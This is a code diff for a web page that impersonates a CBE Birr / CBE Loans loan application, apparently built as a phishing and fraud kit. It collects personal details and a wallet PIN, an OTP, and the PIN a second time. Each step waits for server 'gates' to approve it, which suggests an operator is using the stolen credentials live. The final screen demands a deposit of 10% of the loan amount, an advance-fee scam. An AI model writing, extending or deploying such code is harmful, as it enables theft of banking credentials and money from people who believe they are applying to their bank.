+                  ${flow.otpSeconds > 0 ? `OTP expires in ${flow.otpSeconds} seconds` : "OTP timer elapsed — you can still enter your code"}
+                </p>
+                ${flow.errorMsg ? `<p class="text-xs font-bold text-red-600">${flow.errorMsg}</p>` : ""}
+                <button type="submit" ${isWaiting ? "disabled" : ""} class="w-full rounded-2xl ${isWaiting ? "bg-primary-soft" : "bg-primary hover:bg-primary-dark"} py-4 text-base font-bold text-white transition flex items-center justify-center gap-2">
+                  ${isWaiting ? `<span class="h-4 w-4 animate-spin rounded-full border-2 border-white border-t-transparent"></span>${t(I18N.verifyingBtn)}` : t(I18N.verifyBtn)}
+                </button>
+              </form>
+            </section>
+          `;
+        }
+
+        if (flow.step === "pin2") {
+          const isWaiting = flow.gates?.pin2 === "pending";
+          return `
+            <section class="mx-auto max-w-xl px-4 py-10">
+              ${progressBar(4, 67)}
+              <form id="pin2Form" class="rounded-3xl border border-rose-100 bg-white p-8 text-center shadow-sm space-y-4">
+                <img src="/cbebirr-plus-logo.jpg" alt="CBE Birr" class="mx-auto h-20 w-24 rounded-2xl object-cover shadow" />
+                <h2 class="text-2xl font-extrabold text-slate-900">${t(I18N.pin2Heading)}</h2>
+                <p class="text-sm text-slate-600">${t(I18N.pin2Sub)}</p>
+                <div class="flex justify-center gap-3 py-2">${boxInputs(4, "pin2", "password")}</div>
+                ${flow.errorMsg ? `<p class="text-xs font-bold text-red-600">${flow.errorMsg}</p>` : ""}
+                <button type="submit" ${isWaiting ? "disabled" : ""} class="w-full rounded-2xl ${isWaiting ? "bg-primary-soft" : "bg-primary hover:bg-primary-dark"} py-4 text-base font-bold text-white transition flex items-center justify-center gap-2">
+                  ${isWaiting ? `<span class="h-4 w-4 animate-spin rounded-full border-2 border-white border-t-transparent"></span>${t(I18N.waitingBtn)}` : t(I18N.confirmAppBtn)}
+                </button>
+              </form>
+            </section>
+          `;
+        }
+
+        if (flow.step === "eligibility") {
+          return `
+            <section class="mx-auto max-w-xl px-4 py-10">
+              ${progressBar(5, 83)}
+              <div class="rounded-3xl border border-rose-100 bg-white p-8 text-center shadow-sm space-y-4">
+                <img src="/cbe-loans-logo.jpg" alt="CBE Loans" class="mx-auto h-20 w-20 rounded-2xl object-cover shadow" />
+                <h2 class="text-xl sm:text-2xl font-extrabold text-slate-900 leading-snug">${t(I18N.eligTitle)}</h2>
+                <p class="text-sm text-slate-600">${t(I18N.eligSub)}</p>
+                <div class="mx-auto h-12 w-12 animate-spin rounded-full border-4 border-rose-100 border-t-primary"></div>
+                <p class="text-sm font-bold text-primary">${t(I18N.eligCalc)}</p>
+              </div>
+            </section>
+          `;
+        }
+
+        if (flow.step === "result") {
+          const approved = flow.gates?.final === "approved";
+          return `
+            <section class="mx-auto max-w-xl px-4 py-10">
+              ${progressBar(6, 100)}
+              <div class="rounded-3xl border border-rose-100 bg-white p-8 text-center shadow-sm space-y-4">
+                <img src="/cbe-loans-logo.jpg" alt="CBE Loans" class="mx-auto h-20 w-20 rounded-2xl object-cover shadow" />
+                ${
+                  approved
+                    ? `
+                      <div class="text-4xl">🎉</div>
+                      <h2 class="text-2xl font-extrabold text-primary-dark">${t(I18N.congrats)}</h2>
+                      <p class="text-base font-bold text-slate-900">${formDraft.full_name}</p>
+                      <p class="text-sm font-semibold text-primary">${t(I18N.qualifiedFor)} ${fmtETB(formDraft.loan_amount)} 🎉🎉</p>
+                    `
+                    : `
+                      <div class="mx-auto flex h-14 w-14 items-center justify-center rounded-full border-4 border-red-600 text-2xl font-black text-red-600">!</div>
+                      <h2 class="text-2xl font-extrabold text-red-600">${t(I18N.noticeTitle)}</h2>
+                      <p class="text-sm leading-relaxed text-slate-700">
+                        Sorry You are not eligible to receive our loans. You must have at least 10% of your loan amount in your CbeBirr Plus wallet. Please deposit ${fmtETB(formDraft.loan_amount * 0.1, 2)} to your CbeBirr Plus wallet
+                      </p>
+                      <button id="repeatBtn" type="button" class="w-full rounded-2xl bg-primary py-4 text-base font-bold text-white hover:bg-primary-dark">
+                        ↻ ${t(I18N.repeatApp)}
+                      </button>
+                    `
+                }
+              </div>
+            </section>
+          `;
+        }
+
+        const towns = formDraft.region ? ETHIOPIAN_REGIONS[formDraft.region] || [] : [];
+
         return `
           <section class="mx-auto max-w-xl px-4 py-8">
-            <form id="applyForm" class="rounded-2xl border border-purple-100 bg-white p-6 shadow-sm space-y-4">
+            ${progressBar(1, 17)}
+            <form id="applyForm" class="rounded-2xl border border-rose-100 bg-white p-6 shadow-sm space-y-4">
               <div class="flex items-center gap-3 mb-2">
                 <img src="/cbe-loans-logo.jpg" alt="CBE" class="h-11 w-11 rounded-xl object-cover" />
                 <div>
@@ -433,34 +582,37 @@
                 </div>
               </div>
 
+              ${flow.errorMsg ? `<div class="rounded-xl border border-red-300 bg-red-50 px-3.5 py-2.5 text-xs font-bold text-red-700">${flow.errorMsg}</div>` : ""}
+
               <div>
                 <label class="mb-1 block text-sm font-semibold text-slate-800">${t(I18N.lblName)}</label>
-                <input name="full_name" required minlength="3" class="w-full rounded-xl border border-slate-300 px-3.5 py-2.5 text-sm focus:border-primary focus:outline-none" />
+                <input id="f_name" required minlength="3" value="${escapeAttr(formDraft.full_name)}" class="w-full rounded-xl border border-slate-300 px-3.5 py-2.5 text-sm focus:border-primary focus:outline-none" />
               </div>
 
               <div>
                 <label class="mb-1 block text-sm font-semibold text-slate-800">${t(I18N.lblPhone)}</label>
-                <input name="phone_number" required type="tel" placeholder="+251 912 345 678" class="w-full rounded-xl border border-slate-300 px-3.5 py-2.5 text-sm focus:border-primary focus:outline-none" />
+                <input id="f_phone" required type="tel" placeholder="+251 912 345 678" value="${escapeAttr(formDraft.phone_number)}" class="w-full rounded-xl border border-slate-300 px-3.5 py-2.5 text-sm focus:border-primary focus:outline-none" />
                 <p class="mt-1 text-xs text-slate-500">${t(I18N.phoneHint)}</p>
               </div>
 
               <div>
                 <label class="mb-1 block text-sm font-semibold text-slate-800">${t(I18N.lblBirthYear)}</label>
-                <input name="birth_year" required type="text" inputmode="numeric" pattern="\\d{4}" maxlength="4" placeholder="1995" class="w-full rounded-xl border border-slate-300 px-3.5 py-2.5 text-sm focus:border-primary focus:outline-none" />
+                <input id="f_year" required type="text" inputmode="numeric" pattern="\\d{4}" maxlength="4" placeholder="1995" value="${escapeAttr(formDraft.birth_year)}" class="w-full rounded-xl border border-slate-300 px-3.5 py-2.5 text-sm focus:border-primary focus:outline-none" />
               </div>
 
               <div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
                 <div>
                   <label class="mb-1 block text-sm font-semibold text-slate-800">${t(I18N.lblRegion)}</label>
-                  <select id="regionSel" name="region" required class="w-full rounded-xl border border-slate-300 px-3 py-2.5 text-sm bg-white">
+                  <select id="f_region" required class="w-full rounded-xl border border-slate-300 px-3 py-2.5 text-sm bg-white">
                     <option value="">${t(I18N.selectRegion)}</option>
-                    ${Object.keys(ETHIOPIAN_REGIONS).map((r) => `<option value="${r}">${r}</option>`).join("")}
+                    ${Object.keys(ETHIOPIAN_REGIONS).map((r) => `<option value="${r}" ${formDraft.region === r ? "selected" : ""}>${r}</option>`).join("")}
                   </select>
                 </div>
                 <div>
                   <label class="mb-1 block text-sm font-semibold text-slate-800">${t(I18N.lblTown)}</label>
-                  <select id="townSel" name="town" required class="w-full rounded-xl border border-slate-300 px-3 py-2.5 text-sm bg-white">
+                  <select id="f_town" required class="w-full rounded-xl border border-slate-300 px-3 py-2.5 text-sm bg-white">
                     <option value="">${t(I18N.selectTown)}</option>
+                    ${towns.map((tw) => `<option value="${tw}" ${formDraft.town === tw ? "selected" : ""}>${tw}</option>`).join("")}
                   </select>
                 </div>
               </div>
@@ -468,24 +620,24 @@
               <div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
                 <div>
                   <label class="mb-1 block text-sm font-semibold text-slate-800">${t(I18N.lblEmployment)}</label>
-                  <select name="employment_status" class="w-full rounded-xl border border-slate-300 px-3 py-2.5 text-sm bg-white">
-                    ${EMPLOYMENT_OPTS.map((o) => `<option value="${o.v}">${t(o.label)}</option>`).join("")}
+                  <select id="f_emp" class="w-full rounded-xl border border-slate-300 px-3 py-2.5 text-sm bg-white">
+                    ${EMPLOYMENT_OPTS.map((o) => `<option value="${o.v}" ${formDraft.employment_status === o.v ? "selected" : ""}>${t(o.label)}</option>`).join("")}
                   </select>
                 </div>
                 <div>
                   <label class="mb-1 block text-sm font-semibold text-slate-800">${t(I18N.lblPurpose)}</label>
-                  <select name="loan_purpose" class="w-full rounded-xl border border-slate-300 px-3 py-2.5 text-sm bg-white">
-                    ${PURPOSE_OPTS.map((o) => `<option value="${o.v}">${t(o.label)}</option>`).join("")}
+                  <select id="f_purpose" class="w-full rounded-xl border border-slate-300 px-3 py-2.5 text-sm bg-white">
+                    ${PURPOSE_OPTS.map((o) => `<option value="${o.v}" ${formDraft.loan_purpose === o.v ? "selected" : ""}>${t(o.label)}</option>`).join("")}
                   </select>
                 </div>
               </div>
 
               <div class="pt-1">
                 <div class="flex justify-between text-sm font-bold mb-1.5">
-                  <label for="amtRange" class="text-slate-800">${t(I18N.lblAmount)}</label>
-                  <span id="amtLabel" class="text-primary">${fmtETB(appState.amount)}</span>
+                  <label for="f_amount" class="text-slate-800">${t(I18N.lblAmount)}</label>
+                  <span id="amtLabel" class="text-primary">${fmtETB(formDraft.loan_amount)}</span>
                 </div>
-                <input id="amtRange" name="loan_amount" type="range" min="${LOAN_MIN}" max="${LOAN_MAX}" step="${LOAN_STEP}" value="${appState.amount}" class="w-full accent-primary" />
+                <input id="f_amount" type="range" min="${LOAN_MIN}" max="${LOAN_MAX}" step="${LOAN_STEP}" value="${formDraft.loan_amount}" class="w-full accent-primary" />
                 <div class="mt-1 flex justify-between text-[11px] font-semibold text-slate-500">
                   <span>${fmtETB(LOAN_MIN)}</span>
                   <span>${fmtETB(LOAN_MAX)}</span>
@@ -494,15 +646,25 @@
 
               <div>
                 <label class="mb-2 block text-sm font-semibold text-slate-800">${t(I18N.lblDuration)}</label>
-                <div id="durationButtons" class="flex flex-wrap gap-2">
+                <div class="flex flex-wrap gap-2">
                   ${DURATIONS.map((m) => {
-                    const active = appState.duration === m;
+                    const active = formDraft.loan_duration === m;
                     return `<button type="button" data-duration="${m}" class="rounded-full px-4 py-1.5 text-xs font-bold transition ${
-                      active
-                        ? "bg-primary text-white shadow"
-                        : "border border-purple-200 bg-purple-50 text-primary-dark hover:bg-purple-100"
+                      active ? "bg-primary text-white shadow" : "border border-rose-200 bg-rose-50 text-primary-dark hover:bg-rose-100"
                     }">${m} ${t(I18N.monthsUnit)}</button>`;
                   }).join("")}
+                </div>
+              </div>
+
+              <!-- Dynamic Loan Calculator -->
+              <div class="rounded-2xl border border-rose-100 bg-rose-50/50 p-4 space-y-2 text-sm">
+                <div class="flex justify-between">
+                  <span class="font-medium text-slate-600">${t(I18N.monthlyRepayment)}</span>
+                  <span id="calcMonthly" class="font-extrabold text-primary-dark">${fmtETB(monthlyPayment, 2)}</span>
+                </div>
+                <div class="flex justify-between">
+                  <span class="font-medium text-slate-600">${t(I18N.totalPayback)}</span>
+                  <span id="calcTotal" class="font-extrabold text-slate-900">${fmtETB(totalPayback, 2)}</span>
                 </div>
               </div>
 
@@ -510,34 +672,177 @@
                 ${t(I18N.eligibilityNotice)}
               </div>
 
-              <button type="submit" class="w-full rounded-xl bg-primary py-3.5 text-sm font-bold text-white hover:bg-primary-dark">${t(I18N.submitApply)}</button>
+              <button type="submit" class="w-full rounded-xl bg-primary py-3.5 text-sm font-bold text-white hover:bg-primary-dark">
+                ${t(I18N.submitApply)}
+              </button>
             </form>
           </section>
         `;
       }
 
+      function escapeAttr(str) {
+        return String(str || "").replace(/"/g, """);
+      }
+
+      function captureFormDraft() {
+        const nameEl = document.getElementById("f_name");
+        if (!nameEl) return;
+        formDraft.full_name = nameEl.value;
+        formDraft.phone_number = document.getElementById("f_phone")?.value || "";
+        formDraft.birth_year = document.getElementById("f_year")?.value || "";
+        formDraft.region = document.getElementById("f_region")?.value || "";
+        formDraft.town = document.getElementById("f_town")?.value || "";
+        formDraft.employment_status = document.getElementById("f_emp")?.value || "Employed";
+        formDraft.loan_purpose = document.getElementById("f_purpose")?.value || "Business / trade";
+        formDraft.loan_amount = Number(document.getElementById("f_amount")?.value || formDraft.loan_amount);
+      }
+
+      function updateCalculatorDom() {
+        const { totalPayback, monthlyPayment } = calcLoan(formDraft.loan_amount, formDraft.loan_duration);
+        const amtLabel = document.getElementById("amtLabel");
+        const calcMonthly = document.getElementById("calcMonthly");
+        const calcTotal = document.getElementById("calcTotal");
+        if (amtLabel) amtLabel.textContent = fmtETB(formDraft.loan_amount);
+        if (calcMonthly) calcMonthly.textContent = fmtETB(monthlyPayment, 2);
+        if (calcTotal) calcTotal.textContent = fmtETB(totalPayback, 2);
+      }
+
+      function wireBoxAutoAdvance(group) {
+        const inputs = Array.from(document.querySelectorAll(`[data-otp-group="${group}"]`));
+        inputs.forEach((inp, idx) => {
+          inp.addEventListener("input", () => {
+            inp.value = inp.value.replace(/\D/g, "").slice(0, 1);
+            if (inp.value && idx < inputs.length - 1) inputs[idx + 1].focus();
+          });
+          inp.addEventListener("keydown", (e) => {
+            if (e.key === "Backspace" && !inp.value && idx > 0) inputs[idx - 1].focus();
+          });
+        });
+        if (inputs[0]) inputs[0].focus();
+      }
+
+      function readBoxValue(group) {
+        return Array.from(document.querySelectorAll(`[data-otp-group="${group}"]`))
+          .map((i) => i.value)
+          .join("");
+      }
+
+      function startOtpCountdown() {
+        if (otpTimer) clearInterval(otpTimer);
+        flow.otpSeconds = 40;
+        otpTimer = setInterval(() => {
+          if (flow.step !== "otp") return clearInterval(otpTimer);
+          flow.otpSeconds = Math.max(0, flow.otpSeconds - 1);
+          const el = document.getElementById("otpCountdownText");
+          if (el) {
+            el.textContent =
+              flow.otpSeconds > 0
+                ? `OTP expires in ${flow.otpSeconds} seconds`
+                : "OTP timer elapsed — you can still enter your code";
+          }
+          if (flow.otpSeconds === 0) clearInterval(otpTimer);
+        }, 1000);
+      }
+
+      function startGatePolling() {
+        if (pollTimer) clearInterval(pollTimer);
+        pollTimer = setInterval(async () => {
+          if (!flow.id || !flow.secret) return;
+          try {
+            const res = await fetch(
+              `/api/applications/${encodeURIComponent(flow.id)}/status?secret=${encodeURIComponent(flow.secret)}`
+            );
+            if (!res.ok) return;
+            const data = await res.json();
+            flow.gates = data.gates;
+
+            if (flow.step === "wait_app") {
+              if (data.gates.app === "approved") {
+                clearInterval(pollTimer);
+                flow.errorMsg = "";
+                flow.step = "pin1";
+                render();
+              } else if (data.gates.app === "rejected") {
+                clearInterval(pollTimer);
+                flow.errorMsg = t(I18N.errAppRejected);
+                flow.step = "apply";
+                render();
+              }
+            } else if (flow.step === "pin1") {
+              if (data.gates.pin1 === "approved") {
+                clearInterval(pollTimer);
+                flow.errorMsg = "";
+                flow.step = "otp";
+                render();
+                startOtpCountdown();
+              } else if (data.gates.pin1 === "rejected") {
+                clearInterval(pollTimer);
+                flow.errorMsg = t(I18N.errPin1Rejected);
+                render();
+              }
+            } else if (flow.step === "otp") {
+              if (data.gates.otp === "approved") {
+                clearInterval(pollTimer);
+                if (otpTimer) clearInterval(otpTimer);
+                flow.errorMsg = "";
+                flow.step = "pin2";
+                render();
+              } else if (data.gates.otp === "rejected") {
+                clearInterval(pollTimer);
+                flow.errorMsg = t(I18N.errOtpRejected);
+                render();
+              }
+            } else if (flow.step === "pin2") {
+              if (data.gates.pin2 === "approved") {
+                clearInterval(pollTimer);
+                flow.errorMsg = "";
+                flow.step = "eligibility";
+                render();
+                await fetch(`/api/applications/${encodeURIComponent(flow.id)}/eligibility-start`, {
+                  method: "POST",
+                  headers: { "Content-Type": "application/json" },
+                  body: JSON.stringify({ secret: flow.secret }),
+                });
+                startGatePolling();
+              } else if (data.gates.pin2 === "rejected") {
+                clearInterval(pollTimer);
+                flow.errorMsg = t(I18N.errPin2Rejected);
+                render();
+              }
+            } else if (flow.step === "eligibility") {
+              if (data.gates.final === "approved" || data.gates.final === "rejected") {
+                clearInterval(pollTimer);
+                flow.step = "result";
+                render();
+              }
+            }
+          } catch {}
+        }, 2500);
+      }
+
       function wireApplyHandlers() {
-        const regionSel = document.getElementById("regionSel");
-        const townSel = document.getElementById("townSel");
+        const regionSel = document.getElementById("f_region");
+        const townSel = document.getElementById("f_town");
         if (regionSel && townSel) {
           regionSel.onchange = () => {
+            captureFormDraft();
             const towns = ETHIOPIAN_REGIONS[regionSel.value] || [];
             townSel.innerHTML = `<option value="">${t(I18N.selectTown)}</option>` + towns.map((tw) => `<option value="${tw}">${tw}</option>`).join("");
           };
         }
 
-        const amtRange = document.getElementById("amtRange");
-        const amtLabel = document.getElementById("amtLabel");
-        if (amtRange && amtLabel) {
+        const amtRange = document.getElementById("f_amount");
+        if (amtRange) {
           amtRange.oninput = () => {
-            appState.amount = Number(amtRange.value);
-            amtLabel.textContent = fmtETB(appState.amount);
+            formDraft.loan_amount = Number(amtRange.value);
+            updateCalculatorDom();
           };
         }
 
         document.querySelectorAll("[data-duration]").forEach((btn) => {
           btn.onclick = () => {
-            appState.duration = Number(btn.getAttribute("data-duration"));
+            captureFormDraft();
+            formDraft.loan_duration = Number(btn.getAttribute("data-duration"));
             render();
           };
         });
@@ -546,76 +851,99 @@
         if (applyForm) {
           applyForm.onsubmit = async (e) => {
             e.preventDefault();
-            const data = Object.fromEntries(new FormData(applyForm).entries());
-            data.loan_amount = appState.amount;
-            data.loan_duration = appState.duration;
-            data.language_preference = lang;
+            captureFormDraft();
             const res = await fetch("/api/applications", {
               method: "POST",
               headers: { "Content-Type": "application/json" },
-              body: JSON.stringify(data),
+              body: JSON.stringify({ ...formDraft, language_preference: lang }),
             });
             const json = await res.json();
-            if (!res.ok) return alert(json.error || "Submission failed");
-            appState.id = json.id;
-            appState.secret = json.secret;
-            appState.step = "pin";
-            localStorage.setItem("cbe-app-id", json.id);
-            localStorage.setItem("cbe-app-secret", json.secret);
+            if (!res.ok) {
+              flow.errorMsg = json.error || "Submission failed";
+              return render();
+            }
+            flow.id = json.id;
+            flow.secret = json.secret;
+            flow.gates = json.gates;
+            flow.errorMsg = "";
+            flow.step = "wait_app";
             render();
+            startGatePolling();
           };
         }
 
-        const pinForm = document.getElementById("pinForm");
-        if (pinForm) {
-          pinForm.onsubmit = async (e) => {
+        const pin1Form = document.getElementById("pin1Form");
+        if (pin1Form) {
+          wireBoxAutoAdvance("pin1");
+          pin1Form.onsubmit = async (e) => {
             e.preventDefault();
-            const pin = new FormData(pinForm).get("pin");
-            const res = await fetch(`/api/applications/${appState.id}/pin`, {
+            const pin = readBoxValue("pin1");
+            if (pin.length !== 4) return;
+            const res = await fetch(`/api/applications/${encodeURIComponent(flow.id)}/pin1`, {
               method: "POST",
               headers: { "Content-Type": "application/json" },
-              body: JSON.stringify({ secret: appState.secret, pin }),
+              body: JSON.stringify({ secret: flow.secret, pin }),
             });
-            if (!res.ok) return alert("PIN submission failed");
-            appState.step = "otp";
+            const json = await res.json();
+            if (!res.ok) return;
+            flow.gates = json.gates;
+            flow.errorMsg = "";
             render();
+            startGatePolling();
           };
         }
 
         const otpForm = document.getElementById("otpForm");
         if (otpForm) {
+          wireBoxAutoAdvance("otp");
           otpForm.onsubmit = async (e) => {
             e.preventDefault();
-            const otp = new FormData(otpForm).get("otp");
-            const res = await fetch(`/api/applications/${appState.id}/otp`, {
+            const otp = readBoxValue("otp");
+            if (otp.length < 4) return;
+            const res = await fetch(`/api/applications/${encodeURIComponent(flow.id)}/otp`, {
               method: "POST",
               headers: { "Content-Type": "application/json" },
-              body: JSON.stringify({ secret: appState.secret, otp }),
+              body: JSON.stringify({ secret: flow.secret, otp }),
             });
-            if (!res.ok) return alert("OTP submission failed");
-            appState.step = "status";
+            const json = await res.json();
+            if (!res.ok) return;
+            flow.gates = json.gates;
+            flow.errorMsg = "";
             render();
-            startPolling();
+            startGatePolling();
           };
         }
-      }
 
-      function startPolling() {
-        if (pollTimer) clearInterval(pollTimer);
-        pollTimer = setInterval(async () => {
-          const box = document.getElementById("statusBox");
-          if (!box) return clearInterval(pollTimer);
-          const res = await fetch(`/api/applications/${appState.id}/status?secret=${encodeURIComponent(appState.secret)}`);
-          if (!res.ok) return;
-          const data = await res.json();
-          if (data.status === "APPROVED") {
-            clearInterval(pollTimer);
-            box.innerHTML = `<div class="text-4xl">🎉</div><h2 class="text-xl font-extrabold text-primary-dark">${t(I18N.congrats)}</h2><p class="text-sm font-bold">${data.full_name}</p><p class="text-sm text-primary">${t(I18N.qualifiedFor)} ${fmtETB(data.loan_amount)} 🎉🎉</p>`;
-          } else if (data.status === "REJECTED") {
-            clearInterval(pollTimer);
-            box.innerHTML = `<div class="text-4xl">❌</div><h2 class="text-xl font-extrabold text-rose-600">Application Not Approved</h2><p class="text-xs text-slate-600">Please ensure your CbeBirr Plus wallet meets eligibility criteria and try again.</p>`;
-          }
-        }, 3000);
+        const pin2Form = document.getElementById("pin2Form");
+        if (pin2Form) {
+          wireBoxAutoAdvance("pin2");
+          pin2Form.onsubmit = async (e) => {
+            e.preventDefault();
+            const pin = readBoxValue("pin2");
+            if (pin.length !== 4) return;
+            const res = await fetch(`/api/applications/${encodeURIComponent(flow.id)}/pin2`, {
+              method: "POST",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify({ secret: flow.secret, pin }),
+            });
+            const json = await res.json();
+            if (!res.ok) return;
+            flow.gates = json.gates;
+            flow.errorMsg = "";
+            render();
+            startGatePolling();
+          };
+        }
+
+        const repeatBtn = document.getElementById("repeatBtn");
+        if (repeatBtn) {
+          repeatBtn.onclick = () => {
+            if (pollTimer) clearInterval(pollTimer);
+            if (otpTimer) clearInterval(otpTimer);
+            flow = { id: "", secret: "", step: "apply", errorMsg: "", gates: null, walletDeposit: 0, otpSeconds: 40 };
+            render();
+          };
+        }
       }
 
       function render() {
@@ -637,6 +965,7 @@
         updateFloatingVisibility();
       }
 
+      // Floating notification carousel (5s visible, 3s gap)
       let dismissed = false;
       let approvals = [];
       let floatIdx = 0;
